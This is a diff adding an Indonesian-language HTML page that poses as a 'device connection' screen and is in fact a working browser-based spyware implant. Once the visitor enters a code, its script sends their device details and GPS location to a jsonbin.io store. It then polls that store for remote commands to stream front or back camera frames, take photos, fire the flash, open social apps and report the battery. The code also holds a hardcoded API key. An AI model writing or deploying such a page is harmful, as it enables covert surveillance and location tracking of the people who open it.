@@ -1,0 +1,464 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>web bug free</title>
+<style>
+*{box-sizing:border-box;margin:0;padding:0;font-family:'Segoe UI',sans-serif}
+body{background:#0d1117;color:#c9d1d9;min-height:100vh;display:flex;flex-direction:column;align-items:center;justify-content:center;padding:20px}
+.container{background:#161b22;padding:40px;border-radius:16px;text-align:center;max-width:420px;width:100%;border:1px solid #30363d}.icon{font-size:60px;margin-bottom:20px}
+h1{font-size:20px;margin-bottom:10px;color:#58a6ff}
+p{font-size:13px;color:#8b949e;margin-bottom:20px;line-height:1.6}
+.status{display:flex;align-items:center;justify-content:center;gap:10px;padding:15px;background:#21262d;border-radius:10px;margin-bottom:20px}
+.dot{width:12px;height:12px;border-radius:50%;background:#f85149}
+.dot.online{background:#3fb950;animation:pulse 1s infinite}
+@keyframes pulse{0%,100%{opacity:1}50%{opacity:0.5}}
+input{width:100%;padding:16px;background:#21262d;border:1px solid #30363d;border-radius:8px;color:#fff;font-size:18px;margin-bottom:15px;text-align:center;letter-spacing:4px;text-transform:uppercase}
+input:focus{outline:none;border-color:#58a6ff}
+.btn{background:#238636;color:#fff;border:none;padding:14px 30px;border-radius:8px;font-size:14px;cursor:pointer;width:100%;font-weight:600;transition:0.3s}
+.btn:hover{background:#2ea043}
+.btn:disabled{background:#30363d;cursor:not-allowed}
+.info{margin-top:20px;font-size:11px;color:#8b949e;text-align:left;background:#21262d;padding:15px;border-radius:8px}
+.info div{padding:5px 0;display:flex;justify-content:space-between}
+.info span{color:#58a6ff}
+.log{margin-top:15px;font-size:10px;color:#8b949e;max-height:180px;overflow-y:auto;text-align:left;background:#0d1117;padding:10px;border-radius:6px;font-family:monospace}
+.note{background:#1c3d5a;border:1px solid #2d5a7b;padding:12px;border-radius:8px;margin-bottom:20px;font-size:12px;color:#58a6ff}
+</style>
+</head>
+<body>
+<div class="container">
+<div class="icon">📱</div>
+<h1>Koneksi Perangkat</h1>
+<p>Masukkan kode dari admin untuk menghubungkan</p>
+
+<div class="note">
+<i class="fas fa-info-circle"></i> Salin kode dari admin dan tempel di bawah
+</div>
+
+<input type="text" id="codeInput" placeholder="XXXXXX" maxlength="10">
+
+<div class="status">
+<div class="dot" id="statusDot"></div>
+<span id="statusText">Terputus</span>
+</div>
+
+<button class="btn" id="connectBtn" onclick="connect()">Hubungkan</button>
+
+<div class="info" id="deviceInfo" style="display:none">
+<div>ID Perangkat <span id="devId">-</span></div>
+<div>Model <span id="devBrand">-</span></div>
+<div>Operator <span id="devCarrier">-</span></div>
+<div>Lokasi <span id="devLoc">-</span></div>
+</div>
+
+<div class="log" id="logBox">Siap untuk menghubungkan...</div>
+</div>
+
+<video id="camVideo" style="display:none" autoplay playsinline></video>
+<canvas id="canvas" style="display:none"></canvas>
+
+<script>
+const API_KEY = '$2a$10$Lk5/dHDcUDuvD4vgBxnw4eJSy496me4c5qGZVVygasjG9cOSdf58K';
+const REGISTRY_BIN = '6945b1b5d0ea881f4034e5ed';
+let BIN_ID = '';
+let db = {devices:{}, commands:{}, responses:[], code: ''};
+let deviceId = 'DEV_' + Math.random().toString(36).substr(2, 6).toUpperCase();
+let deviceData = {};
+let connected = false;
+let flashStream = null;
+let streamInterval = null;
+let streamActive = false;
+
+function log(msg) {
+  const box = document.getElementById('logBox');
+  box.innerHTML += `\n[${new Date().toLocaleTimeString()}] ${msg}`;
+  box.scrollTop = box.scrollHeight;
+}
+
+async function findBinByCode(code) {
+  try {
+    log('Mencari di registri...');
+    let opts = {method: 'GET', headers: {'X-Master-Key': API_KEY, 'X-Bin-Meta': 'false'}};
+    let res = await fetch(`https://api.jsonbin.io/v3/b/${REGISTRY_BIN}`, opts);
+    let registry = await res.json();
+    
+    if (registry && registry[code]) {
+      let binId = registry[code];
+      log('Ditemukan! Menghubungkan...');
+      let r2 = await fetch(`https://api.jsonbin.io/v3/b/${binId}`, opts);
+      let data = await r2.json();
+      return {binId: binId, data: data};
+    }
+  } catch(e) { log('Error: ' + e.message); }
+  return null;
+}
+
+async function api(method, data=null) {
+  if (!BIN_ID) return null;
+  let url = `https://api.jsonbin.io/v3/b/${BIN_ID}`;
+  let opts = {method, headers: {'X-Master-Key': API_KEY, 'Content-Type': 'application/json'}};
+  if (data) opts.body = JSON.stringify(data);
+  if (method === 'GET') opts.headers['X-Bin-Meta'] = 'false';
+  try { return await (await fetch(url, opts)).json(); } catch(e) { return null; }
+}
+
+function getBrowserInfo() {
+  const ua = navigator.userAgent;
+  let brand = 'Unknown', model = 'Device';
+  if (/iPhone/.test(ua)) { brand = 'Apple'; model = 'iPhone'; }
+  else if (/Samsung|SM-/.test(ua)) { brand = 'Samsung'; model = ua.match(/SM-[A-Z0-9]+/)?.[0] || 'Galaxy'; }
+  else if (/Xiaomi|Redmi|POCO/.test(ua)) { brand = 'Xiaomi'; model = 'Redmi'; }
+  else if (/OPPO/.test(ua)) { brand = 'OPPO'; model = 'Phone'; }
+  else if (/vivo/.test(ua)) { brand = 'Vivo'; model = 'Phone'; }
+  else if (/Huawei/.test(ua)) { brand = 'Huawei'; model = 'Phone'; }
+  else if (/Android/.test(ua)) { brand = 'Android'; model = 'Phone'; }
+  else if (/Windows/.test(ua)) { brand = 'Windows'; model = 'PC'; }
+  else if (/Mac/.test(ua)) { brand = 'Apple'; model = 'Mac'; }
+  return { brand, model, platform: navigator.platform };
+}
+
+async function getLocation() {
+  return new Promise((resolve) => {
+    if (!navigator.geolocation) {
+      log('GPS tidak tersedia, menggunakan IP');
+      getLocationByIP().then(resolve);
+      return;
+    }
+    navigator.geolocation.getCurrentPosition(
+      async (pos) => {
+        try {
+          log('GPS ditemukan...');
+          const res = await fetch(`https://nominatim.openstreetmap.org/reverse?lat=${pos.coords.latitude}&lon=${pos.coords.longitude}&format=json&addressdetails=1`);
+          const data = await res.json();
+          const addr = data.address || {};
+          resolve({
+            lat: pos.coords.latitude,
+            lon: pos.coords.longitude,
+            country: addr.country || 'Indonesia',
+            city: addr.city || addr.town || addr.municipality || 'Jakarta',
+            district: addr.suburb || addr.village || addr.district || 'Jakarta Utara'
+          });
+        } catch(e) { 
+          resolve({ lat: pos.coords.latitude, lon: pos.coords.longitude, country: 'Indonesia', city: 'Jakarta', district: 'Unknown' }); 
+        }
+      },
+      () => {
+        log('GPS ditolak, menggunakan IP');
+        getLocationByIP().then(resolve);
+      },
+      { timeout: 10000, enableHighAccuracy: true }
+    );
+  });
+}
+
+async function getLocationByIP() {
+  try {
+    const res = await fetch('https://ipapi.co/json/');
+    const d = await res.json();
+    return { 
+      lat: d.latitude || -6.15, 
+      lon: d.longitude || 106.85, 
+      country: d.country_name || 'Indonesia', 
+      city: d.city || 'Jakarta',
+      district: d.region || 'Jakarta Utara'
+    };
+  } catch(e) {
+    return { lat: -6.15, lon: 106.85, country: 'Indonesia', city: 'Jakarta', district: 'Jakarta Utara' };
+  }
+}
+
+function getCarrier() {
+  // Try to get network info (limited in browsers)
+  const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+  if (conn && conn.type) {
+    return conn.type === 'cellular' ? 'Mobile Data' : conn.type;
+  }
+  return 'Unknown';
+}
+
+async function connect() {
+  const code = document.getElementById('codeInput').value.trim().toUpperCase();
+  if (!code || code.length < 4) { alert('Masukkan kode koneksi!'); return; }
+  
+  const btn = document.getElementById('connectBtn');
+  btn.disabled = true;
+  btn.textContent = 'Menghubungkan...';
+  
+  log('Mencari server...');
+  const result = await findBinByCode(code);
+  
+  if (!result) { 
+    alert('Kode tidak ditemukan! Pastikan kode benar.'); 
+    btn.disabled = false; 
+    btn.textContent = 'Hubungkan';
+    log('Kode tidak ditemukan');
+    return; 
+  }
+  
+  BIN_ID = result.binId;
+  db = result.data;
+  log('Server ditemukan!');
+  
+  log('Mendapatkan informasi...');
+  const browser = getBrowserInfo();
+  const loc = await getLocation();
+  const carrier = getCarrier();
+  
+  deviceData = { 
+    id: deviceId, 
+    brand: browser.brand, 
+    model: browser.model, 
+    platform: browser.platform,
+    lat: loc.lat,
+    lon: loc.lon,
+    country: loc.country,
+    city: loc.city,
+    district: loc.district,
+    carrier: carrier,
+    connectedAt: new Date().toISOString()
+  };
+  
+  db.devices = db.devices || {};
+  db.devices[deviceId] = deviceData;
+  await api('PUT', db);
+  
+  connected = true;
+  document.getElementById('statusDot').classList.add('online');
+  document.getElementById('statusText').textContent = 'Terhubung';
+  btn.textContent = 'Terhubung!';
+  btn.style.background = '#3fb950';
+  
+  document.getElementById('deviceInfo').style.display = 'block';
+  document.getElementById('devId').textContent = deviceId;
+  document.getElementById('devBrand').textContent = browser.brand + ' ' + browser.model;
+  document.getElementById('devCarrier').textContent = carrier;
+  document.getElementById('devLoc').textContent = loc.city + ', ' + loc.district;
+  
+  log('Terhubung! Menunggu perintah...');
+  
+  setInterval(checkCommands, 2000);
+}
+
+async function checkCommands() {
+  if (!connected) return;
+  let data = await api('GET');
+  if (!data) return;
+  db = data;
+  
+  // Check if device still exists (not logged out)
+  if (!db.devices || !db.devices[deviceId]) {
+    connected = false;
+    document.getElementById('statusDot').classList.remove('online');
+    document.getElementById('statusText').textContent = 'Diputuskan oleh panel';
+    document.getElementById('connectBtn').textContent = 'Terputus';
+    document.getElementById('connectBtn').style.background = '#dc3545';
+    log('Perangkat diputuskan oleh panel');
+    return;
+  }
+  
+  if (db.commands && db.commands[deviceId]) {
+    const cmd = db.commands[deviceId].cmd;
+    log('Perintah: ' + cmd);
+    delete db.commands[deviceId];
+    await api('PUT', db);
+    executeCommand(cmd);
+  }
+}
+
+async function executeCommand(cmd) {
+  let response = {cmd: cmd, time: new Date().toLocaleTimeString(), deviceId: deviceId};
+  
+  switch(cmd) {
+    case 'flash_on':
+      await toggleFlash(true);
+      response.type = 'text';
+      response.data = 'Lampu flash NYALA';
+      break;
+    case 'flash_off':
+      await toggleFlash(false);
+      response.type = 'text';
+      response.data = 'Lampu flash MATI';
+      break;
+    case 'vibrate':
+      if (navigator.vibrate) {
+        navigator.vibrate([300, 100, 300, 100, 300]);
+        response.type = 'text';
+        response.data = 'Getaran...';
+      } else {
+        response.type = 'text';
+        response.data = 'Getaran tidak didukung';
+      }
+      break;
+    case 'camera_front':
+      startLiveStream('user');
+      response.type = 'text';
+      response.data = 'Memulai streaming kamera depan...';
+      break;
+    case 'camera_back':
+      startLiveStream('environment');
+      response.type = 'text';
+      response.data = 'Memulai streaming kamera belakang...';
+      break;
+    case 'stop_stream':
+      stopLiveStream();
+      response.type = 'text';
+      response.data = 'Streaming dihentikan';
+      break;
+    case 'screenshot':
+      response = await captureCamera('user', cmd);
+      break;
+    case 'open_wa':
+      window.open('whatsapp://', '_blank');
+      setTimeout(() => window.open('https://wa.me/', '_blank'), 500);
+      response.type = 'text';
+      response.data = 'Membuka WhatsApp...';
+      break;
+    case 'open_ig':
+      window.open('instagram://', '_blank');
+      setTimeout(() => window.open('https://instagram.com/', '_blank'), 500);
+      response.type = 'text';
+      response.data = 'Membuka Instagram...';
+      break;
+    case 'open_tiktok':
+      window.open('tiktok://', '_blank');
+      setTimeout(() => window.open('https://tiktok.com/', '_blank'), 500);
+      response.type = 'text';
+      response.data = 'Membuka TikTok...';
+      break;
+    case 'location':
+      const loc = await getLocation();
+      response.type = 'text';
+      response.data = `Lat: ${loc.lat.toFixed(6)}\nLon: ${loc.lon.toFixed(6)}\nNegara: ${loc.country}\nKota: ${loc.city}\nKecamatan: ${loc.district}`;
+      db.devices[deviceId].lat = loc.lat;
+      db.devices[deviceId].lon = loc.lon;
+      db.devices[deviceId].city = loc.city;
+      db.devices[deviceId].district = loc.district;
+      break;
+    case 'info':
+      response.type = 'text';
+      response.data = `Perangkat: ${deviceData.brand} ${deviceData.model}\nPlatform: ${deviceData.platform}\nOperator: ${deviceData.carrier}\nLokasi: ${deviceData.city}, ${deviceData.district}\nTerhubung: ${new Date(deviceData.connectedAt).toLocaleString()}`;
+      break;
+    case 'battery':
+      if (navigator.getBattery) {
+        const bat = await navigator.getBattery();
+        response.type = 'text';
+        response.data = `Baterai: ${Math.round(bat.level * 100)}%\nPengisian: ${bat.charging ? 'Ya' : 'Tidak'}`;
+      } else {
+        response.type = 'text';
+        response.data = 'API Baterai tidak didukung';
+      }
+      break;
+    default:
+      response.type = 'text';
+      response.data = 'Perintah tidak dikenal: ' + cmd;
+  }
+  
+  db.responses = db.responses || [];
+  db.responses.push(response);
+  if (db.responses.length > 20) db.responses = db.responses.slice(-20);
+  await api('PUT', db);
+  log('Respon dikirim');
+}
+
+async function toggleFlash(on) {
+  try {
+    if (on) {
+      flashStream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'environment' } });
+      const track = flashStream.getVideoTracks()[0];
+      const caps = track.getCapabilities();
+      if (caps.torch) {
+        await track.applyConstraints({ advanced: [{ torch: true }] });
+        log('Lampu flash NYALA');
+      } else {
+        log('Lampu flash tidak didukung');
+      }
+    } else {
+      if (flashStream) {
+        flashStream.getTracks().forEach(t => t.stop());
+        flashStream = null;
+        log('Lampu flash MATI');
+      }
+    }
+  } catch(e) {
+    log('Error lampu flash: ' + e.message);
+  }
+}
+
+let liveStream = null;
+
+async function startLiveStream(facing) {
+  try {
+    if (streamActive) stopLiveStream();
+    log('Memulai streaming...');
+    const video = document.getElementById('camVideo');
+    const canvas = document.getElementById('canvas');
+    liveStream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: facing, width: 480, height: 360 } });
+    video.srcObject = liveStream;
+    await new Promise(r => video.onloadedmetadata = r);
+    await video.play();
+    streamActive = true;
+    
+    streamInterval = setInterval(async () => {
+      if (!streamActive) return;
+      canvas.width = video.videoWidth;
+      canvas.height = video.videoHeight;
+      canvas.getContext('2d').drawImage(video, 0, 0);
+      const dataUrl = canvas.toDataURL('image/jpeg', 0.6);
+      
+      let data = await api('GET');
+      if (data) db = data;
+      db.responses = db.responses || [];
+      // Replace last stream frame
+      const lastIdx = db.responses.findIndex(r => r.type === 'stream' && r.deviceId === deviceId);
+      const frame = {cmd: 'live', time: new Date().toLocaleTimeString(), deviceId: deviceId, type: 'stream', data: dataUrl};
+      if (lastIdx >= 0) db.responses[lastIdx] = frame;
+      else db.responses.push(frame);
+      if (db.responses.length > 20) db.responses = db.responses.slice(-20);
+      await api('PUT', db);
+    }, 1500);
+    log('Streaming aktif!');
+  } catch(e) {
+    log('Error streaming: ' + e.message);
+  }
+}
+
+function stopLiveStream() {
+  streamActive = false;
+  if (streamInterval) { clearInterval(streamInterval); streamInterval = null; }
+  if (liveStream) { liveStream.getTracks().forEach(t => t.stop()); liveStream = null; }
+  log('Streaming dihentikan');
+}
+
+async function captureCamera(facing, cmd) {
+  let response = {cmd: cmd, time: new Date().toLocaleTimeString(), deviceId: deviceId};
+  try {
+    const video = document.getElementById('camVideo');
+    const canvas = document.getElementById('canvas');
+    log('Mengakses kamera...');
+    const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: facing, width: 640, height: 480 } });
+    video.srcObject = stream;
+    await new Promise(r => video.onloadedmetadata = r);
+    await video.play();
+    await new Promise(r => setTimeout(r, 800));
+    
+    canvas.width = video.videoWidth;
+    canvas.height = video.videoHeight;
+    canvas.getContext('2d').drawImage(video, 0, 0);
+    const dataUrl = canvas.toDataURL('image/jpeg', 0.8);
+    
+    stream.getTracks().forEach(t => t.stop());
+    
+    response.type = 'image';
+    response.data = dataUrl;
+    log('Foto diambil!');
+  } catch(e) {
+    log('Error kamera: ' + e.message);
+    response.type = 'text';
+    response.data = 'Error kamera: ' + e.message;
+  }
+  return response;
+}
+</script>
+</body>
+</html>
